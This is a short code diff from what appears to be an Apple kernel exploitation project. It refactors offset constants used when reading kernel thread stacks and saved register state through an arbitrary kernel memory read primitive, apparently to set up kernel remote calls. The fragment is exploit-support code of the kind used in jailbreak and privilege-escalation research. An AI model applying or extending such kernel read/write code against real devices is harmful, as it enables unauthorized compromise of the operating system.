@@ -217,9 +217,9 @@ static BOOL RCIOWorkerRead64(uint64_t address, uint64_t* value) {
 
 static BOOL RCIOWorkerFindTROStackSignature(uint64_t savedState, uint64_t kernelSP, uint64_t dummyTro, uint64_t masks, uint64_t* troSlot, uint64_t* maskSlot) {
     const KRWDuoRemoteCallOffsets* o = &kKRWDuoRemoteCallOffsetsCurrent;
-    if (o->arm_kernel_saved_state_sp < 0x10) return NO;
+    if (RCArmKernelSavedStateSPOffset < 0x10) return NO;
     uint64_t rawFP = 0;
-    if (!RCIOWorkerRead64(savedState + o->arm_kernel_saved_state_sp - 0x10, &rawFP)) return NO;
+    if (!RCIOWorkerRead64(savedState + RCArmKernelSavedStateSPOffset - 0x10, &rawFP)) return NO;
     uint64_t fp = RCDemoPointerForAccess(rawFP);
     uint64_t spill = 0;
     for (unsigned frame = 0; frame < 16; ++frame) {
@@ -342,9 +342,9 @@ static void* RCIOWorkerTROScript(void* rawState) {
     uint32_t failurePhase = 0;
     for (unsigned attempt = 1; attempt <= 3; ++attempt) {
         result.phase = 2;
-        if (RCIOWorkerRead64(plan.helperThread + o->thread_machine_kstackptr, &raw)) {
+        if (RCIOWorkerRead64(plan.helperThread + RCThreadKernelStackOffset, &raw)) {
             kstack = RCDemoPointerForAccess(raw);
-            if (RCDemoKernelPointer(kstack) && RCIOWorkerRead64(kstack + o->arm_kernel_saved_state_sp, &savedSP)) {
+            if (RCDemoKernelPointer(kstack) && RCIOWorkerRead64(kstack + RCArmKernelSavedStateSPOffset, &savedSP)) {
                 result.kernelSP = RCDemoPointerForAccess(savedSP);
                 if (RCDemoKernelPointer(result.kernelSP)) break;
             }
